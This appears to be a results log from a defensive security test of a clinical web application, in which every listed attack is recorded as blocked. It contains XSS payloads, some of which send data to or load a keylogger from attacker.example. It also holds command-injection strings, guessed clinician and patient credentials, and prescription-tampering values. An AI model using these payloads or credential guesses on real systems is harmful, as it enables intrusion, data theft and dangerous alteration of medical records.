+app+os+db+data,xss,<svg><script>alert(1)</script></svg>,0,payload escaped or removed; CSP blocks inline script
+app+os+db+data,xss,<body onload=alert(1)>,0,payload escaped or removed; CSP blocks inline script
+app+os+db+data,xss,"<iframe src=""javascript:alert(1)""></iframe>",0,payload escaped or removed; CSP blocks inline script
+app+os+db+data,xss,"<a href=""javascript:alert(1)"">Lab results</a>",0,payload escaped or removed; CSP blocks inline script
+app+os+db+data,xss,<details open ontoggle=alert(1)>,0,payload escaped or removed; CSP blocks inline script
+app+os+db+data,xss,<input autofocus onfocus=alert(1)>,0,payload escaped or removed; CSP blocks inline script
+app+os+db+data,xss,<video><source onerror=alert(1)></video>,0,payload escaped or removed; CSP blocks inline script
+app+os+db+data,xss,<marquee onstart=alert(1)>Urgent</marquee>,0,payload escaped or removed; CSP blocks inline script
+app+os+db+data,xss,<ScRiPt>alert(1)</ScRiPt>,0,payload escaped or removed; CSP blocks inline script
+app+os+db+data,xss,<script>new Image().src='https://attacker.example/?'+localStorage.length</script>,0,payload escaped or removed; CSP blocks inline script
+app+os+db+data,xss,"""><script>alert(1)</script>",0,payload escaped or removed; CSP blocks inline script
+app+os+db+data,xss,"<div style=""width:100%;height:100%"" onmouseover=alert(1)>Review</div>",0,payload escaped or removed; CSP blocks inline script
+app+os+db+data,xss,"<object data=""javascript:alert(1)""></object>",0,payload escaped or removed; CSP blocks inline script
+app+os+db+data,xss,<math><mtext><script>alert(1)</script></mtext></math>,0,payload escaped or removed; CSP blocks inline script
+app+os+db+data,xss,"<script src=""https://attacker.example/keylogger.js""></script>",0,payload escaped or removed; CSP blocks inline script
+app+os+db+data,cmdi,127.0.0.1; touch pwned.txt,0,no injected command executed
+app+os+db+data,cmdi,127.0.0.1 && touch pwned.txt,0,no injected command executed
+app+os+db+data,cmdi,127.0.0.1 || touch pwned.txt,0,no injected command executed
+app+os+db+data,cmdi,127.0.0.1 | touch pwned.txt,0,no injected command executed
+app+os+db+data,cmdi,127.0.0.1 & touch pwned.txt; wait,0,no injected command executed
+app+os+db+data,cmdi,$(touch pwned.txt),0,no injected command executed
+app+os+db+data,cmdi,`touch pwned.txt`,0,no injected command executed
+app+os+db+data,cmdi,127.0.0.1\ntouch pwned.txt,0,no injected command executed
+app+os+db+data,cmdi,127.0.0.1;touch${IFS}pwned.txt,0,no injected command executed
+app+os+db+data,cmdi,127.0.0.1; echo owned > pwned.txt,0,no injected command executed
+app+os+db+data,cmdi,127.0.0.1; printf x > pwned.txt,0,no injected command executed
+app+os+db+data,cmdi,127.0.0.1; cp /etc/hosts pwned.txt,0,no injected command executed
+app+os+db+data,cmdi,127.0.0.1; sh -c 'touch pwned.txt',0,no injected command executed
+app+os+db+data,cmdi,"127.0.0.1; python3 -c ""open('pwned.txt','w')""",0,no injected command executed
+app+os+db+data,cmdi,127.0.0.1 $(touch pwned.txt),0,no injected command executed
+app+os+db+data,cmdi,"127.0.0.1;{touch,pwned.txt}",0,no injected command executed
+app+os+db+data,cmdi,localhost; t''ouch pwned.txt,0,no injected command executed
+app+os+db+data,cmdi,localhost; t\ouch pwned.txt,0,no injected command executed
+app+os+db+data,cmdi,invalid-host || touch pwned.txt,0,no injected command executed
+app+os+db+data,cmdi,127.0.0.1; :> pwned.txt,0,no injected command executed
+app+os+db+data,stuffing,dr.nguyen:password123,0,login rejected
+app+os+db+data,stuffing,dr.nguyen:Nguyen1985,0,login rejected
+app+os+db+data,stuffing,dr.tran:Summer2023!,0,login rejected
+app+os+db+data,stuffing,dr.tran:summer2023,0,login rejected
+app+os+db+data,stuffing,admin:admin,0,login rejected
+app+os+db+data,stuffing,admin:Admin123!,0,login rejected
+app+os+db+data,stuffing,admin:P@ssw0rd,0,login rejected
+app+os+db+data,stuffing,nurse.le:letmein123,0,login rejected
+app+os+db+data,stuffing,nurse.le:letmein,0,login rejected
+app+os+db+data,stuffing,an.patient:123456,0,login rejected
+app+os+db+data,stuffing,an.patient:Mango2020,0,login rejected
+app+os+db+data,stuffing,binh.patient:qwerty,0,login rejected
+app+os+db+data,stuffing,binh.patient:Binh1985,0,login rejected
+app+os+db+data,stuffing,hoang.em:iloveyou,0,login rejected
+app+os+db+data,stuffing,le.cuong:Cuong@72,0,login rejected
+app+os+db+data,stuffing,pham.dung:dung2001,0,login rejected
+app+os+db+data,stuffing,reception:Welcome1,0,login rejected
+app+os+db+data,stuffing,it.support:Support2024,0,login rejected
+app+os+db+data,stuffing,pharmacy:Pharm123,0,login rejected
+app+os+db+data,stuffing,lab.tech:LabTech!1,0,login rejected
+app+os+db+data,tampering,dose=5000 mg twice daily,0,database refused the change (prescriptions are append-only)
+app+os+db+data,tampering,dose=500 mg four times daily,0,database refused the change (prescriptions are append-only)
+app+os+db+data,tampering,dose=50 mg twice daily,0,database refused the change (prescriptions are append-only)
+app+os+db+data,tampering,dose=0 mg,0,database refused the change (prescriptions are append-only)
+app+os+db+data,tampering,dose=500 mg every hour,0,database refused the change (prescriptions are append-only)
+app+os+db+data,tampering,dose=5 g once daily,0,database refused the change (prescriptions are append-only)
+app+os+db+data,tampering,drug=Glibenclamide,0,database refused the change (prescriptions are append-only)
+app+os+db+data,tampering,drug=Insulin glargine,0,database refused the change (prescriptions are append-only)
+app+os+db+data,tampering,drug=Warfarin,0,database refused the change (prescriptions are append-only)
+app+os+db+data,tampering,drug=Morphine,0,database refused the change (prescriptions are append-only)
+app+os+db+data,tampering,drug=Fentanyl,0,database refused the change (prescriptions are append-only)
+app+os+db+data,tampering,drug=Metformin XR,0,database refused the change (prescriptions are append-only)
+app+os+db+data,tampering,issued_at=2026-10-01T09:15:00,0,database refused the change (prescriptions are append-only)
+app+os+db+data,tampering,issued_at=2025-11-02T09:15:00,0,database refused the change (prescriptions are append-only)
+app+os+db+data,tampering,issued_at=2027-01-01T00:00:00,0,database refused the change (prescriptions are append-only)
+app+os+db+data,tampering,clinician_id=4,0,database refused the change (prescriptions are append-only)
+app+os+db+data,tampering,clinician_id=5,0,database refused the change (prescriptions are append-only)
+app+os+db+data,tampering,clinician_id=6,0,database refused the change (prescriptions are append-only)
+app+os+db+data,tampering,patient_id=2,0,database refused the change (prescriptions are append-only)
+app+os+db+data,tampering,patient_id=3,0,database refused the change (prescriptions are append-only)
